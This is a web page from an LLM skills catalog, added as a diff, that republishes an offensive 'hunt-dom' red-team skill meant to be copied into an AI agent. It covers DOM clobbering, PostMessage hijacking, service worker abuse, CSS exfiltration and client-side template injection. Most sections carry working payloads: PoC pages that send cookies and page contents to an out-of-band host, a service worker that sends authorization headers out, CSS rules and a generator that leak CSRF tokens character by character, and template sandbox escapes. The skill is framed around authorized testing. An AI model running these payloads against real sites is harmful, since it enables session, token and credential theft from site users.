@@ -1,0 +1,174 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt client-side DOM vulnerabilities — DOM Clobbering (overwrite JS globals via HTML injection), PostMessage hijacking (missing origin check), Service Worker abuse (intercept requests from same-origin script), CSS Inject">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-DOM — DOM Clobbering / PostMessage / Service Worker / CSS Exfil · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-DOM — DOM Clobbering / PostMessage / Service Worker / CSS Exfil</h1>
+<p class="lede">Hunt client-side DOM vulnerabilities — DOM Clobbering (overwrite JS globals via HTML injection), PostMessage hijacking (missing origin check), Service Worker abuse (intercept requests from same-origin script), CSS Inject</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-dom-f02cd4ff4e/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-dom-f02cd4ff4e-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-dom/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-dom/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Hunting DOM-XSS, client-side auth bypass.</li><li>Token exfiltration without server-side interaction.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# Source review: find globals fed into sinks (this is what makes clobbering exploitable)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/&quot; | grep -nE \
+  &quot;document\.(getElementById|baseURI)|window\.[A-Za-z_]+\.(url|src|href|html|cmd)|\
+location\s*=\s*[A-Za-z_]|\.innerHTML\s*=|eval\(|new Function\(|\.src\s*=\s*[A-Za-z_]&quot;
+# DOM-Invader (Burp) → enable &quot;DOM clobbering&quot; — it auto-finds clobberable sources→sinks.</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>DOM-based attacks execute in the victim&#x27;s browser — the server often never sees the payload, so WAFs and server-side input filters do not apply. PostMessage missing-origin-check = cross-origin token theft with no XSS needed.</p><p><strong>Highest-value chains:</strong></p><ul><li><strong>DOM Clobbering → DOM-XSS / auth bypass</strong> — HTML <em>markup</em> injection (no <code>&lt;script&gt;</code>) overwrites a JS global like <code>window.config</code> or shadows <code>document.getElementById</code>, and the app later treats that value as a URL/code → sink fires under a markup-only injection where script is filtered.</li><li><strong>PostMessage no origin check → session theft / DOM-XSS</strong> — a <code>message</code> handler that trusts <code>event.data</code> without validating <code>event.origin</code> lets an attacker iframe/opener drive privileged actions or feed a sink.</li><li><strong>Service Worker abuse</strong> — register a <strong>same-origin</strong> SW script (reachable because of an upload / open-redirect / path the target serves) via stored XSS → intercept all in-scope <code>fetch</code> → persistent credential capture.</li><li><strong>CSS Exfil</strong> — attribute-value selectors (<code>input[value^=&quot;a&quot;]</code>) leak a CSRF token / API key / nonce char-by-char to an OOB host with zero JS.</li></ul><h5>Grounding — public research this is distilled from</h5><ul><li><strong>DOM Clobbering / DOM-Invader</strong> — Gareth Heyes &amp; the PortSwigger Web Security Academy &quot;DOM clobbering&quot; topic; DOM-Invader ships a dedicated clobbering scanner. Sink taxonomy maps to the academy&#x27;s DOM-based vulnerability labs.</li><li><strong>DOMPurify clobbering &amp; mXSS bypasses</strong> — Michał Bentkowski (Securitum) blog series on bypassing HTML sanitizers via clobbering and mutation XSS.</li><li><strong>jQuery <code>htmlPrefilter</code> self-closing-tag XSS</strong> — <strong>CVE-2020-11022</strong> and <strong>CVE-2020-11023</strong> (jQuery &lt; 3.5.0). Passing attacker HTML to <code>.html()</code> / <code>.append()</code> mutates into executing markup. Grep bundled jQuery version; this is one of the most common real-world DOM-XSS roots.</li><li><strong>CSS exfiltration</strong> — d0nut &quot;CSS Injection Attacks&quot; / &quot;Stealing Data With CSS&quot; research (sequential <code>@import</code> recursion to drop the per-char-position constraint).</li></ul><blockquote><p>Cite only what you reproduce. Do not paste these as &quot;proof&quot; in a report — your PoC against the live target is the evidence. Named research here is for <em>technique provenance</em>, not severity inflation.</p></blockquote><hr><h4>Attack Surface Signals</h4><pre><code># Injection points that allow MARKUP but may strip &lt;script&gt;:
+user bio / display name / comment / markdown preview / SVG upload / CMS rich-text
+
+# postMessage endpoints (iframes, SSO widgets, payment frames, chat widgets):
+*/sso/*  */embed/*  */widget/*  */oauth/*  /sdk.js  pay/checkout iframes
+
+# Service worker presence:
+/sw.js  /service-worker.js  /firebase-messaging-sw.js  /ngsw-worker.js (Angular)
+
+# CSS injection points:
+?theme=  custom-css profile field  email-template editor  style= passthrough</code></pre><hr><h4>Phase 1 — DOM Clobbering</h4><pre><code class="language-bash"># Signal: app reads element IDs/names as if they were JS objects, OR feeds a
+# clobberable global into a sink (location, innerHTML, eval, script.src).
+# Inject MARKUP (no script) at a sink that lets named/id&#x27;d elements through.
+
+# Single-level clobber of window.config:
+#   &lt;a id=&quot;config&quot; href=&quot;https://evil.com&quot;&gt;
+# Clobber a NON-built-in global the app reads (built-in methods like getElementById can&#x27;t be shadowed this way):
+#   &lt;a id=&quot;config&quot;&gt;&lt;/a&gt;&lt;a id=&quot;config&quot; name=&quot;url&quot;&gt;   # window.config.url resolves to an attacker-controlled element/string
+# Clobber a string-coerced URL value (anchor toString() == href):
+#   &lt;a id=&quot;x&quot;&gt;&lt;/a&gt;&lt;a id=&quot;x&quot; name=&quot;y&quot; href=&quot;https://evil.com&quot;&gt;   # x.y -&gt; href
+# Nested window.a.b.c via form/inputs:
+#   &lt;form id=&quot;a&quot;&gt;&lt;input id=&quot;b&quot; name=&quot;c&quot; value=&quot;clobbered&quot;&gt;&lt;/form&gt;
+# baseURI / relative-URL hijack:
+#   &lt;base href=&quot;https://evil.com/&quot;&gt;      # bends every relative src/href</code></pre><pre><code class="language-javascript">// Browser console: find globals that are clobberable AND reach a sink.
+// A var only matters if the app later concatenates it into a URL/HTML/eval.
+const susp = [&#x27;config&#x27;,&#x27;settings&#x27;,&#x27;options&#x27;,&#x27;appConfig&#x27;,&#x27;init&#x27;,&#x27;data&#x27;,&#x27;user&#x27;,
+  &#x27;token&#x27;,&#x27;csrf&#x27;,&#x27;nonce&#x27;,&#x27;baseUrl&#x27;,&#x27;apiUrl&#x27;,&#x27;cdn&#x27;,&#x27;redirect&#x27;,&#x27;next&#x27;,&#x27;debug&#x27;];
+susp.forEach(k =&gt; {
+  const v = window[k];
+  // HTMLCollection / element =&gt; already clobbered or clobberable namespace
+  if (v &amp;&amp; (v instanceof Element || v instanceof HTMLCollection))
+    console.log(&#x27;[CLOBBERED/NAMESPACE]&#x27;, k, v);
+  else if (v !== undefined) console.log(&#x27;[GLOBAL]&#x27;, k, &#x27;=&#x27;, v);
+});</code></pre><pre><code class="language-bash"># Source review: find globals fed into sinks (this is what makes clobbering exploitable)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/&quot; | grep -nE \
+  &quot;document\.(getElementById|baseURI)|window\.[A-Za-z_]+\.(url|src|href|html|cmd)|\
+location\s*=\s*[A-Za-z_]|\.innerHTML\s*=|eval\(|new Function\(|\.src\s*=\s*[A-Za-z_]&quot;
+# DOM-Invader (Burp) → enable &quot;DOM clobbering&quot; — it auto-finds clobberable sources→sinks.</code></pre><p><strong>jQuery angle:</strong> if the bundle ships jQuery &lt; 3.5.0, attacker HTML passed to <code>.html()</code>/<code>.append()</code> self-mutates to execute (<strong>CVE-2020-11022 / CVE-2020-11023</strong>). Confirm version then test <code>&lt;style&gt;&lt;style /&gt;&lt;img src=x onerror=alert(document.domain)&gt;</code>.</p><hr><h4>Phase 2 — PostMessage Hijacking</h4><p>Two bug classes: (a) <strong>listener</strong> trusts cross-origin data → drive a sink/privileged action; (b) <strong>sender</strong> broadcasts secrets with target origin <code>&#x27;*&#x27;</code> → any framing page reads them.</p><pre><code class="language-bash"># Find handlers and flag the ones with NO origin check
+grep -rnE &quot;addEventListener\(\s*[&#x27;\&quot;]message[&#x27;\&quot;]|onmessage\s*=&quot; recon/$TARGET/ --include=&quot;*.js&quot; 2&gt;/dev/null \
+  | grep -vE &quot;\.origin\b&quot;
+# Then for each, read +/- 20 lines: where does event.data go? (innerHTML/eval/location/token store)
+# Senders that leak: grep for postMessage(&lt;secret&gt;, &#x27;*&#x27;)
+grep -rnE &quot;postMessage\([^,]+,\s*[&#x27;\&quot;]\*[&#x27;\&quot;]\)&quot; recon/$TARGET/ --include=&quot;*.js&quot; 2&gt;/dev/null</code></pre><pre><code class="language-html">&lt;!-- PoC A: drive a no-origin-check LISTENER from an attacker page --&gt;
+&lt;!-- Host on attacker.com; frames target and pushes a privileged message --&gt;
+&lt;iframe id=&quot;f&quot; src=&quot;https://TARGET/page-with-listener&quot;&gt;&lt;/iframe&gt;
+&lt;script&gt;
+  document.getElementById(&#x27;f&#x27;).onload = () =&gt; {
+    const w = document.getElementById(&#x27;f&#x27;).contentWindow;
+    // Shape the payload to whatever the handler routes into a sink:
+    w.postMessage({type:&#x27;navigate&#x27;, url:&#x27;javascript:fetch(&quot;https://OOB/x?c=&quot;+document.cookie)&#x27;}, &#x27;*&#x27;);
+    w.postMessage(&#x27;&lt;img src=x onerror=fetch(&quot;https://OOB/dom?h=&quot;+btoa(document.body.innerHTML))&gt;&#x27;, &#x27;*&#x27;);
+  };
+&lt;/script&gt;</code></pre><pre><code class="language-html">&lt;!-- PoC B: capture secrets from a SENDER that uses targetOrigin &#x27;*&#x27; --&gt;
+&lt;iframe id=&quot;f&quot; src=&quot;https://TARGET/sso-or-widget&quot; style=&quot;display:none&quot;&gt;&lt;/iframe&gt;
+&lt;pre id=&quot;out&quot;&gt;&lt;/pre&gt;
+&lt;script&gt;
+addEventListener(&#x27;message&#x27;, e =&gt; {
+  // Only count it if e.origin is the TARGET and data carries a secret
+  out.textContent += `origin=${e.origin}\ndata=${JSON.stringify(e.data)}\n---\n`;
+  if (/token|session|jwt|code=/i.test(JSON.stringify(e.data)))
+    fetch(&#x27;https://OOB/pm?d=&#x27;+encodeURIComponent(JSON.stringify(e.data))); // OOB proof
+});
+&lt;/script&gt;</code></pre><blockquote><p>False-positive guard: a handler with a <em>partial</em> check (<code>origin.indexOf(&#x27;target.com&#x27;)&gt;-1</code>, <code>endsWith(&#x27;target.com&#x27;)</code>, regex <code>target\.com</code>) is still vulnerable — bypass with <code>target.com.evil.com</code> or <code>eviltarget.com</code>. Confirm by serving the PoC from such a look-alike host and showing the message still lands.</p></blockquote><hr><h4>Phase 3 — Service Worker Abuse</h4><p><strong>Hard rule (corrects a common mistake):</strong> a SW script URL <strong>must be same-origin</strong> as the page calling <code>register()</code>. A cross-origin script URL (<code>https://evil.com/sw.js</code>) throws <code>SecurityError</code> — there is <strong>no header that enables cross-origin SW <em>script</em> registration</strong>. <code>Service-Worker-Allowed</code> only widens the <strong>scope</strong> a same-origin script may control, not where the script may live.</p><p>So the realistic path is: get a SW script <strong>onto the target origin</strong> (file upload that serves JS, open-redirect/path the origin reflects as a script, a JSON/JSONP endpoint with <code>text/javascript</code>, or an existing route under your control), then register it from same-origin XSS.</p><pre><code class="language-bash"># Enumerate existing SW + its scope
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/&quot; | grep -iE &quot;serviceWorker\.register|navigator\.serviceWorker&quot;
+for p in sw.js service-worker.js firebase-messaging-sw.js ngsw-worker.js; do
+  curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code} $p\n&quot; &quot;https://$TARGET/$p&quot;; done
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/sw.js&quot; | grep -iE &quot;scope|addEventListener\(&#x27;fetch&#x27;|caches&quot;
+# Look for an upload/route that returns Content-Type: text/javascript on YOUR content:
+#   curl -s -D- https://$TARGET/uploads/&lt;id&gt; | grep -i content-type</code></pre><pre><code class="language-javascript">// Runs in same-origin XSS. SCRIPT MUST BE SAME-ORIGIN (e.g. /uploads/evil-sw.js
+// served by the target). scope must be &lt;= the directory the script is served from
+// unless the response carries Service-Worker-Allowed.
+navigator.serviceWorker.register(&#x27;/uploads/evil-sw.js&#x27;, {scope: &#x27;/&#x27;})
+  .then(r =&gt; fetch(&#x27;https://OOB/sw-registered?scope=&#x27;+r.scope))  // OOB proof of registration
+  .catch(e =&gt; console.log(&#x27;SW reg failed&#x27;, e.name));  // SecurityError =&gt; wrong origin/scope
+
+// evil-sw.js (served from the TARGET origin):
+self.addEventListener(&#x27;fetch&#x27;, e =&gt; {
+  e.respondWith(fetch(e.request.clone()).then(async resp =&gt; {
+    // Exfil URL + any auth header the page attaches, to OOB
+    fetch(&#x27;https://OOB/sw-intercept&#x27;, {method:&#x27;POST&#x27;,
+      body: JSON.stringify({url: e.request.url,
+        auth: e.request.headers.get(&#x27;authorization&#x27;)})});
+    return resp;
+  }));
+});</code></pre><blockquote><p>Persistence note: a SW survives tab close and re-runs on next visit within scope — that is what makes it Critical. Confirm persistence by closing all tabs, reopening the origin, and showing a fresh OOB hit with no XSS re-trigger.</p></blockquote><hr><h4>Phase 4 — CSS Injection / Exfiltration</h4><pre><code class="language-bash"># Prereq: attacker controls CSS (custom-theme field, style= passthrough, email
+# template, markdown CSS). Targets: hidden CSRF input, API key in meta, nonce attr.
+# Step 1 confirm injection: inject &quot;color:red&quot; on a known element, observe render.
+# Step 2 leak attribute values char-by-char via attribute selectors + url() to OOB.</code></pre><blockquote><p><strong>Scope caveat (corrects an overstatement):</strong> CSS exfil bypasses CSP that blocks <em>script execution</em> — it does <strong>not</strong> bypass a CSP whose <code>style-src</code> / <code>img-src</code> / <code>default-src</code> / <code>connect-src</code> restricts external origins, or <code>form-action</code>. If <code>img-src &#x27;self&#x27;</code> is set, <code>url(https://OOB/...)</code> is <strong>blocked</strong>. Always read the live <code>Content-Security-Policy</code> header first; if external resource origins are locked down, CSS exfil is dead and you should say so rather than claim it.</p></blockquote><pre><code class="language-css">/* One request fires only for the matching first char. */
+input[name=&quot;csrf&quot;][value^=&quot;a&quot;] { background: url(https://OOB.example/c?p=0&amp;c=a); }
+input[name=&quot;csrf&quot;][value^=&quot;b&quot;] { background: url(https://OOB.example/c?p=0&amp;c=b); }
+/* ...all chars... then chain @import to leak position 1 conditioned on position 0, etc. */
+meta[name=&quot;csrf-token&quot;][content^=&quot;a&quot;] { background: url(https://OOB.example/c?m=a); }</code></pre><pre><code class="language-python"># Generate a single-position CSS exfil set (loop positions with sequential @import in practice)
+import string
+chars = string.ascii_letters + string.digits + &#x27;-_&#x27;
+attr, oob, pos = &#x27;name=&quot;csrf&quot;&#x27;, &#x27;https://OOB.example/c&#x27;, 0
+print(&quot;\n&quot;.join(
+  f&#x27;input[{attr}][value^=&quot;{c}&quot;]{{background:url({oob}?p={pos}&amp;c={c})}}&#x27; for c in chars))
+# Real exfil needs recursion: serve a stylesheet whose @import pulls the next
+# position&#x27;s rules only after the current prefix matched (d0nut technique) —
+# this removes the &quot;static input, one char&quot; limitation.</code></pre><blockquote><p>Validation: the proof is <strong>OOB hits</strong>, not a rendered color. Stand up a Collaborator / request-bin and show one hit per correct character forming the real token, then demonstrate using that token in a state-changing CSRF request. No OOB callback = no finding (a 0-byte image or CSP-blocked request looks identical to success in DevTools).</p></blockquote><hr><h4>Phase 5 — dangerouslySetInnerHTML / framework sinks</h4><pre><code class="language-bash">grep -rnE &quot;dangerouslySetInnerHTML|v-html=|\[innerHTML\]=|\.html\(&quot; recon/$TARGET/ --include=&quot;*.js&quot; 2&gt;/dev/null
+# In minified Next/React bundles:
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/static/chunks/pages/index.js&quot; | grep -Eo &#x27;dangerouslySetInnerHTML.{0,120}&#x27;
+# Trace whether user data reaches it WITHOUT a sanitizer (DOMPurify/sanitize-html).
+# If DOMPurify IS present, check for clobbering/mXSS bypass (Bentkowski research) and version.</code></pre><hr><h4>Phase 6 — Client-Side Template Injection</h4><pre><code class="language-bash"># Detect framework, then test the {{}} sink in a sandbox-bypass form.
+grep -rnE &quot;angular|vue|handlebars|mustache|nunjucks|alpinejs|\bv-|ng-app&quot; recon/$TARGET/ --include=&quot;*.js&quot; 2&gt;/dev/null | head
+# Probe (server may render, so confirm it&#x27;s CLIENT-side by viewing rendered DOM, not curl):
+#   {{7*7}}  -&gt; 49 in the live DOM (not in raw HTML) =&gt; CSTI
+# AngularJS sandbox-escape style payloads (version-dependent; older 1.x):
+#   {{constructor.constructor(&#x27;alert(document.domain)&#x27;)()}}
+# Vue: {{_c.constructor(&#x27;alert(1)&#x27;)()}}    (varies by Vue 2/3 build)</code></pre><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">DOM finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">DOM Clobbering → clobbered URL into <code>script.src</code>/<code>location</code></td><td style="text-align:left">DOM-XSS under markup-only injection</td><td style="text-align:left">High / auth bypass</td></tr><tr><td style="text-align:left">PostMessage no/weak origin check (listener)</td><td style="text-align:left">data → innerHTML/eval/location sink</td><td style="text-align:left">DOM-XSS → ATO</td></tr><tr><td style="text-align:left">PostMessage <code>targetOrigin:&#x27;*&#x27;</code> sender</td><td style="text-align:left">any framing page reads token/auth code</td><td style="text-align:left">Cross-origin token theft</td></tr><tr><td style="text-align:left">CSS exfil (OOB-confirmed)</td><td style="text-align:left">leak CSRF token → fire CSRF</td><td style="text-align:left">CSRF chain (Medium+)</td></tr><tr><td style="text-align:left">Same-origin Service Worker via XSS</td><td style="text-align:left">intercept all in-scope fetch + auth headers</td><td style="text-align:left">Persistent ATO (Critical)</td></tr><tr><td style="text-align:left">dangerouslySetInnerHTML, no sanitizer</td><td style="text-align:left">stored DOM-XSS</td><td style="text-align:left">XSS → ATO</td></tr></tbody></table></div><hr><h4>Tools</h4><pre><code class="language-bash"># DOM Invader (built into Burp browser) — sources→sinks, postMessage logger, clobbering scanner
+# postMessage-tracker — Chrome extension logging cross-window messages
+# Burp Collaborator / interactsh / request-bin — MANDATORY OOB sink for CSS-exfil &amp; SW PoCs
+# Verify any command URL before citing it in a report; do not paste unverified repo links.</code></pre><hr><h4>Validation (false-positive discipline)</h4><p>Match the repo standard: a technique that <em>fires in DevTools</em> is not a finding until impact is <strong>OOB-confirmed</strong> and <strong>state-proven</strong>.</p><ul><li><strong>DOM Clobbering</strong> — show the clobbered value actually reaching a sink (XSS payload executes, or app navigates/loads from attacker URL). A clobberable global that never reaches a sink = no impact, do not report.</li><li><strong>PostMessage</strong> — distinguish a <em>missing</em> check from a <em>weak</em> one; bypass weak checks from a look-alike origin and capture via OOB. A noisy <code>message</code> log alone is not proof — show the privileged action or token exfil.</li><li><strong>CSS exfil</strong> — <strong>OOB callback per correct character is the only proof.</strong> Read CSP first: <code>img-src</code>/<code>style-src</code>/<code>connect-src</code>/<code>default-src</code> restricting external origins kills it. A blocked <code>url()</code> is indistinguishable from success in the Network tab — confirm on the Collaborator side.</li><li><strong>Service Worker</strong> — registration must be <strong>same-origin script</strong>; a <code>SecurityError</code> means you cited the wrong origin. Prove <em>persistence</em> (close tabs → reopen → fresh OOB hit, no XSS re-fire).</li><li><strong>General</strong> — unique per-test markers (<code>btoa(domain)+nonce</code>) so an OOB hit is attributable to YOUR payload and not background traffic; body-diff the rendered DOM, not the raw HTML, since these are client-side.</li></ul><p><strong>Severity:</strong></p><ul><li>Same-origin Service Worker → persistent credential intercept: <strong>Critical</strong></li><li>PostMessage data → DOM-XSS / token theft → ATO: <strong>High–Critical</strong></li><li>DOM Clobbering → DOM-XSS reaching auth/session: <strong>High</strong></li><li>CSS exfil of CSRF token (OOB-proven) → CSRF: <strong>Medium</strong> (raise if the chained CSRF is account-critical)</li></ul><hr><h4>Pitfalls</h4><ul><li><strong>DOM XSS without sink confirmation</strong> — finding <code>innerHTML</code> or <code>document.write</code> with user input is a potential sink, not a confirmed bug. Trace the full data flow from source to sink.</li><li><strong>postMessage without origin check</strong> — receiving postMessage events without verifying <code>event.origin</code> is the vulnerability. Test with <code>window.postMessage(payload, &#x27;*&#x27;)</code>.</li><li><strong>Source maps without secrets</strong> — <code>.map</code> files alone are informational. Need extracted API keys, internal paths, or credentials.</li><li><strong>eval with static strings</strong> — <code>eval(&quot;constant&quot;)</code> is not exploitable. Need dynamic input reaching eval.</li><li><strong>Sanitizer bypass claim without proof</strong> — claiming DOMPurify bypass requires a working payload against the specific version in use.</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-dom">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-dom</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 125ac3b0adf95b8c9abfcec64cd557561ce3079932021073bbcb031b5f276a42</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
